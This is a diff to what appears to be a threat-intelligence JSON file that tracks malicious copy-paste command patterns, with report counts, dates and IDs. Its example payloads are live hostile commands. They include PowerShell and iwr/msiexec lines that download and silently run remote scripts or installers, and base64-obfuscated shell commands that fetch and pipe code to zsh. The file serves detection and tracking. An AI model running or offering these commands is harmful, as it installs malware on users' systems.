@@ -765,32 +765,12 @@
     ]
   },
   {
-    "Pattern": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl '<URL>';powershell -ep bypass -File $fl\"",
-    "DistinctPayloadCount": 4,
-    "ReportCount": 4,
-    "FirstSeen": "2026-12-09T16:53:54.036000+00:00",
-    "LastSeen": "2026-12-14T10:30:57.164000+00:00",
-    "ReportIds": [
-      "cmxgdazz702690omlcxiyqmaq",
-      "cmxmg7sun040s0omlry7stkty",
-      "cmxmxqlgw06990oml3r0u0bpt",
-      "cmxn4ts8s0fik0omlehensg24"
-    ],
-    "PayloadExamples": [
-      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/CzdDekika';powershell -ep bypass -File $fl\"",
-      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/HOb3znr';powershell -ep bypass -File $fl\"",
-      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/Ni2oCIN';powershell -ep bypass -File $fl\"",
-      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/zvjliP0';powershell -ep bypass -File $fl\""
-    ]
-  },
-  {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 3,
-    "ReportCount": 56,
-    "FirstSeen": "2026-12-09T17:23:52.232000+00:00",
+    "ReportCount": 55,
+    "FirstSeen": "2026-12-10T01:42:21.871000+00:00",
     "LastSeen": "2026-12-16T15:47:52.974000+00:00",
     "ReportIds": [
-      "cmxgedjhc03c70omlduo7clid",
       "cmxgw6lxv04400omlz0bn4amt",
       "cmxo0bp35145n0omlrnv9uqj0",
       "cmxo0cb1o146j0omlikk8em5s",
@@ -854,13 +834,29 @@
     ]
   },
   {
+    "Pattern": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl '<URL>';powershell -ep bypass -File $fl\"",
+    "DistinctPayloadCount": 3,
+    "ReportCount": 3,
+    "FirstSeen": "2026-12-13T23:02:00.700000+00:00",
+    "LastSeen": "2026-12-14T10:30:57.164000+00:00",
+    "ReportIds": [
+      "cmxmg7sun040s0omlry7stkty",
+      "cmxmxqlgw06990oml3r0u0bpt",
+      "cmxn4ts8s0fik0omlehensg24"
+    ],
+    "PayloadExamples": [
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/CzdDekika';powershell -ep bypass -File $fl\"",
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/Ni2oCIN';powershell -ep bypass -File $fl\"",
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/zvjliP0';powershell -ep bypass -File $fl\""
+    ]
+  },
+  {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 13,
-    "FirstSeen": "2026-12-09T17:15:13.930000+00:00",
+    "ReportCount": 12,
+    "FirstSeen": "2026-12-09T18:05:05.106000+00:00",
     "LastSeen": "2026-12-11T22:51:18.530000+00:00",
     "ReportIds": [
-      "cmxge2fk8033c0omln3w22wvp",
       "cmxgfujkd04i90omlm5qr7o9f",
       "cmxgg4fov04ok0omljesc8557",
       "cmxggc5tk04zp0omlnxhx46xm",
@@ -1223,19 +1219,6 @@
     ],
     "PayloadExamples": [
       "_96c8=e2f623220f;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC81NGZjMTA3NjU0M2Y4YzQ0MWU0NzQzYzQ3MTJjMjViN2E3OWY5ZDAxMTc0NDBkYTI0MmQxMTIxODIxNzNhMTBlJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
-    ]
-  },
-  {
-    "Pattern": "_aa46=4ae930af;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC85ZDllZjM5NzExY2E4Mjk1MmJjMmQ4ZGY1YTk1MTU4Y2FjZTY1ZTNhY2Q5NzNiMzFmZTgwNjM1ODBkOTE2ZGIzJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-09T16:53:23.801000+00:00",
-    "LastSeen": "2026-12-09T16:53:23.801000+00:00",
-    "ReportIds": [
-      "cmxgdacnd025r0omluajq720n"
-    ],
-    "PayloadExamples": [
-      "_aa46=4ae930af;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC85ZDllZjM5NzExY2E4Mjk1MmJjMmQ4ZGY1YTk1MTU4Y2FjZTY1ZTNhY2Q5NzNiMzFmZTgwNjM1ODBkOTE2ZGIzJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
     ]
   },
   {
